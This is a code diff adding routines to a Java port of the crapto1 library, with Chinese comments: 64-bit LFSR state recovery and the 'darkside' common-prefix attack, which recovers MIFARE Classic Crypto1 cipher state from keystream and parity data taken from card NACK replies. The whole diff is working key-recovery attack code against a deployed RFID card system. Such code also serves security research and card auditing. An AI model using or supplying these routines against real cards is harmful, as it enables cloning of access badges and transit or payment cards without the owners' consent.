@@ -342,6 +342,179 @@ public final class Crapto1 {
     private static int[] scratchOdd;
     private static int[] scratchEven;
 
+    // ── lfsr_recovery64（darkside / 64-bit keystream 用）────
+
+    private static final int[] S1 = {0x62141, 0x310A0, 0x18850, 0x0C428, 0x06214,
+            0x0310A, 0x85E30, 0xC69AD, 0x634D6, 0xB5CDE, 0xDE8DA, 0x6F46D, 0xB3C83,
+            0x59E41, 0xA8995, 0xD027F, 0x6813F, 0x3409F, 0x9E6FA};
+    private static final int[] S2 = {0x3A557B00, 0x5D2ABD80, 0x2E955EC0, 0x174AAF60,
+            0x0BA557B0, 0x05D2ABD8, 0x0449DE68, 0x048464B0, 0x42423258, 0x278192A8,
+            0x156042D0, 0x0AB02168, 0x43F89B30, 0x61FC4D98, 0x765EAD48, 0x7D8FDD20,
+            0x7EC7EE90, 0x7F63F748, 0x79117020};
+    private static final int[] T1 = {
+            0x4F37D, 0x279BE, 0x97A6A, 0x4BD35, 0x25E9A, 0x12F4D, 0x097A6, 0x80D66,
+            0xC4006, 0x62003, 0xB56B4, 0x5AB5A, 0xA9318, 0xD0F39, 0x6879C, 0xB057B,
+            0x582BD, 0x2C15E, 0x160AF, 0x8F6E2, 0xC3DC4, 0xE5857, 0x72C2B, 0x39615,
+            0x98DBF, 0xC806A, 0xE0680, 0x70340, 0x381A0, 0x98665, 0x4C332, 0xA272C};
+    private static final int[] T2 = {0x3C88B810, 0x5E445C08, 0x2982A580, 0x14C152C0,
+            0x4A60A960, 0x253054B0, 0x52982A58, 0x2FEC9EA8, 0x1156C4D0, 0x08AB6268,
+            0x42F53AB0, 0x217A9D58, 0x161DC528, 0x0DAE6910, 0x46D73488, 0x25CB11C0,
+            0x52E588E0, 0x6972C470, 0x34B96238, 0x5CFC3A98, 0x28DE96C8, 0x12CFC0E0,
+            0x4967E070, 0x64B3F038, 0x74F97398, 0x7CDC3248, 0x38CE92A0, 0x1C674950,
+            0x0E33A4A8, 0x01B959D0, 0x40DCACE8, 0x26CEDDF0};
+    private static final int[] C1 = {0x846B5, 0x4235A, 0x211AD};
+    private static final int[] C2 = {0x1A822E0, 0x21A822E0, 0x21A822E0};
+
+    /**
+     * 從 64-bit keystream（ks2, ks3）還原可能的 Crypto1 狀態。
+     * 回傳扁平陣列 [odd0, even0, odd1, even1, ...]。
+     */
+    public static synchronized int[] lfsrRecovery64(int ks2, int ks3) {
+        int[] oks = new int[32];
+        int[] eks = new int[32];
+        int[] hi = new int[32];
+        int low = 0, win = 0;
+        int[] table = new int[1 << 16];
+        Out out = new Out();
+
+        for (int i = 30; i >= 0; i -= 2) {
+            oks[i >> 1] = bit(ks2, i ^ 24);
+            oks[16 + (i >> 1)] = bit(ks3, i ^ 24);
+        }
+        for (int i = 31; i >= 0; i -= 2) {
+            eks[i >> 1] = bit(ks2, i ^ 24);
+            eks[16 + (i >> 1)] = bit(ks3, i ^ 24);
+        }
+
+        for (int i = 0xfffff; i >= 0; --i) {
+            if (filter(i) != oks[0]) continue;
+
+            int tail = 0;
+            table[0] = i;
+            for (int j = 1; tail >= 0 && j < 29; ++j) {
+                tail = extendTableSimple(table, 0, tail, oks[j]);
+            }
+            if (tail < 0) continue;
+
+            for (int j = 0; j < 19; ++j) low = (low << 1) | parity(i & S1[j]);
+            for (int j = 0; j < 32; ++j) hi[j] = parity(i & T1[j]);
+
+            for (; tail >= 0; --tail) {
+                boolean skip = false;
+                for (int j = 0; j < 3; ++j) {
+                    table[tail] = table[tail] << 1;
+                    table[tail] |= parity((i & C1[j]) ^ (table[tail] & C2[j]));
+                    if (filter(table[tail]) != oks[29 + j]) { skip = true; break; }
+                }
+                if (skip) continue;
+
+                for (int j = 0; j < 19; ++j) win = (win << 1) | parity(table[tail] & S2[j]);
+                win ^= low;
+
+                for (int j = 0; j < 32; ++j) {
+                    win = (win << 1) ^ hi[j] ^ parity(table[tail] & T2[j]);
+                    if (filter(win) != eks[j]) { skip = true; break; }
+                }
+                if (skip) continue;
+
+                table[tail] = (table[tail] << 1) | parity(LF_POLY_EVEN & table[tail]);
+                out.add(table[tail] ^ parity(LF_POLY_ODD & win), win);
+            }
+        }
+
+        int[] res = new int[out.n * 2];
+        for (int i = 0; i < out.n; i++) {
+            res[i * 2] = out.odd[i];
+            res[i * 2 + 1] = out.even[i];
+        }
+        return res;
+    }
+
+    // ── darkside：lfsr_prefix_ks / check_pfx_parity / lfsr_common_prefix ──
+
+    private static final int[][] FASTFWD = {
+            {0, 0x4BC53, 0xECB1, 0x450E2, 0x25E29, 0x6E27A, 0x2B298, 0x60ECB},
+            {0, 0x1D962, 0x4BC53, 0x56531, 0xECB1, 0x135D3, 0x450E2, 0x58980}
+    };
+
+    /** 回傳候選前綴（21-bit）列表，結尾為 -1（0xFFFFFFFF） */
+    public static int[] lfsrPrefixKs(int[] ks, int isOdd) {
+        int size = (1 << 21) - 1;
+        int[] cand = new int[1 << 21];
+        for (int i = 0; i <= size; ++i) cand[i] = i;
+
+        for (int c = 0; c < 8; ++c) {
+            for (int i = 0; i <= size; ++i) {
+                int entry = cand[i] ^ FASTFWD[isOdd][c];
+                if (filter(entry >>> 1) != bit(ks[c], isOdd)
+                        || filter(entry) != bit(ks[c], isOdd + 2)) {
+                    cand[i--] = cand[size--];
+                }
+            }
+        }
+        cand[size + 1] = -1;
+        int[] res = new int[size + 2];
+        System.arraycopy(cand, 0, res, 0, size + 2);
+        return res;
+    }
+
+    private static boolean checkPfxParity(int prefix, int rresp, int[][] par,
+                                          int odd, int even, int[] out) {
+        int good = 1;
+        State sl = new State();
+        for (int c = 0; good != 0 && c < 8; ++c) {
+            sl.odd = odd ^ FASTFWD[1][c];
+            sl.even = even ^ FASTFWD[0][c];
+            lfsrRollbackBit(sl, 0, 0);
+            lfsrRollbackBit(sl, 0, 0);
+            int ks3 = lfsrRollbackBit(sl, 0, 0);
+            int ks2 = lfsrRollbackWord(sl, 0, 0);
+            int ks1 = lfsrRollbackWord(sl, prefix | (c << 5), 1);
+            int nr = ks1 ^ (prefix | (c << 5));
+            int rr = ks2 ^ rresp;
+            good &= parity(nr & 0x000000ff) ^ par[c][3] ^ bit(ks2, 24);
+            good &= parity(rr & 0xff000000) ^ par[c][4] ^ bit(ks2, 16);
+            good &= parity(rr & 0x00ff0000) ^ par[c][5] ^ bit(ks2, 8);
+            good &= parity(rr & 0x0000ff00) ^ par[c][6] ^ bit(ks2, 0);
+            good &= parity(rr & 0x000000ff) ^ par[c][7] ^ ks3;
+        }
+        if (good != 0) {
+            out[0] = sl.odd;
+            out[1] = sl.even;
+        }
+        return good != 0;
+    }
+
+    /**
+     * Darkside（common prefix）攻擊：給 8 個 NACK keystream（ks[8]）與 parity（par[8][8]）。
+     * 回傳扁平陣列 [odd0, even0, ...]（候選 Crypto1 狀態，已餵入 tag nonce）。
+     */
+    public static synchronized int[] lfsrCommonPrefix(int pfx, int rr, int[] ks, int[][] par) {
+        int[] odd = lfsrPrefixKs(ks, 1);
+        int[] even = lfsrPrefixKs(ks, 0);
+        Out out = new Out();
+        int[] tmp = new int[2];
+
+        for (int oi = 0; oi < odd.length && odd[oi] != -1; oi++) {
+            for (int ei = 0; ei < even.length && even[ei] != -1; ei++) {
+                for (int top = 0; top < 64; top++) {
+                    odd[oi] += 1 << 21;
+                    even[ei] += ((top & 7) == 0 ? 2 : 1) << 21;
+                    if (checkPfxParity(pfx, rr, par, odd[oi], even[ei], tmp)) {
+                        out.add(tmp[0], tmp[1]);
+                    }
+                }
+            }
+        }
+
+        int[] res = new int[out.n * 2];
+        for (int i = 0; i < out.n; i++) {
+            res[i * 2] = out.odd[i];
+            res[i * 2 + 1] = out.even[i];
+        }
+        return res;
+    }
+
     /**
      * 從 32-bit keystream（ks2）與已知輸入（in，通常是 Nt ^ uid）還原可能的 Crypto1 狀態。
      * 回傳扁平陣列 [odd0, even0, odd1, even1, ...]。
